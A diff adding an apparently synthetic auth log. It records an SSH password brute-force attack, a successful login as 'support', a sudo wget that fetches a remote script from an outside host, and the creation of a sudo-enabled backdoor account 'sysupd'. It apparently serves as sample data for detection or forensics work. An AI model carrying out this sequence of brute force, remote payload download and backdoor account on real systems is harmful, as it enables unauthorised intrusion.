@@ -1,0 +1,30 @@
+May  4 03:14:02 srv-web01 sshd[2211]: Failed password for invalid user git from 203.0.113.53 port 47284 ssh2
+May  4 03:14:05 srv-web01 sshd[2211]: Failed password for invalid user user from 203.0.113.53 port 55596 ssh2
+May  4 03:14:07 srv-web01 sshd[2211]: Failed password for invalid user user from 203.0.113.53 port 51804 ssh2
+May  4 03:14:08 srv-web01 sshd[2211]: Failed password for invalid user test from 203.0.113.53 port 51779 ssh2
+May  4 03:14:09 srv-web01 sshd[2211]: Failed password for invalid user ubuntu from 203.0.113.53 port 47278 ssh2
+May  4 03:14:10 srv-web01 sshd[2211]: Failed password for invalid user git from 203.0.113.53 port 51451 ssh2
+May  4 03:14:12 srv-web01 sshd[2211]: Failed password for invalid user admin from 203.0.113.53 port 45282 ssh2
+May  4 03:14:13 srv-web01 sshd[2211]: Failed password for invalid user oracle from 203.0.113.53 port 56317 ssh2
+May  4 03:14:14 srv-web01 sshd[2211]: Failed password for invalid user ubuntu from 203.0.113.53 port 50099 ssh2
+May  4 03:14:17 srv-web01 sshd[2211]: Failed password for invalid user postgres from 203.0.113.53 port 56623 ssh2
+May  4 03:14:20 srv-web01 sshd[2211]: Failed password for invalid user user from 203.0.113.53 port 48714 ssh2
+May  4 03:14:22 srv-web01 sshd[2211]: Failed password for invalid user test from 203.0.113.53 port 51567 ssh2
+May  4 03:14:25 srv-web01 sshd[2211]: Failed password for invalid user admin from 203.0.113.53 port 42296 ssh2
+May  4 03:14:27 srv-web01 sshd[2211]: Failed password for invalid user git from 203.0.113.53 port 56678 ssh2
+May  4 03:14:30 srv-web01 sshd[2211]: Failed password for invalid user oracle from 203.0.113.53 port 40847 ssh2
+May  4 03:14:33 srv-web01 sshd[2211]: Failed password for invalid user test from 203.0.113.53 port 44659 ssh2
+May  4 03:14:35 srv-web01 sshd[2211]: Failed password for invalid user test from 203.0.113.53 port 41028 ssh2
+May  4 03:14:38 srv-web01 sshd[2211]: Failed password for invalid user test from 203.0.113.53 port 50112 ssh2
+May  4 03:14:39 srv-web01 sshd[2211]: Failed password for invalid user admin from 203.0.113.53 port 53416 ssh2
+May  4 03:14:42 srv-web01 sshd[2211]: Failed password for invalid user ubuntu from 203.0.113.53 port 45147 ssh2
+May  4 03:14:45 srv-web01 sshd[2211]: Failed password for invalid user git from 203.0.113.53 port 52271 ssh2
+May  4 03:14:48 srv-web01 sshd[2211]: Failed password for invalid user oracle from 203.0.113.53 port 59569 ssh2
+May  4 03:14:50 srv-web01 sshd[2211]: Failed password for invalid user oracle from 203.0.113.53 port 43680 ssh2
+May  4 03:14:51 srv-web01 sshd[2211]: Failed password for invalid user postgres from 203.0.113.53 port 59786 ssh2
+May  4 03:14:53 srv-web01 sshd[2211]: Failed password for invalid user admin from 203.0.113.53 port 44343 ssh2
+May  4 03:14:58 srv-web01 sshd[2260]: Accepted password for support from 203.0.113.53 port 52111 ssh2
+May  4 03:14:59 srv-web01 systemd-logind[612]: New session 41 of user support.
+May  4 03:15:34 srv-web01 sudo:  support : TTY=pts/0 ; PWD=/home/support ; USER=root ; COMMAND=/usr/bin/wget http://198.51.100.99/x.sh -O /tmp/x.sh
+May  4 03:15:58 srv-web01 useradd[2301]: new user: name=sysupd, UID=1002, GID=1002, home=/home/sysupd, shell=/bin/bash
+May  4 03:16:05 srv-web01 usermod[2305]: add 'sysupd' to group 'sudo'
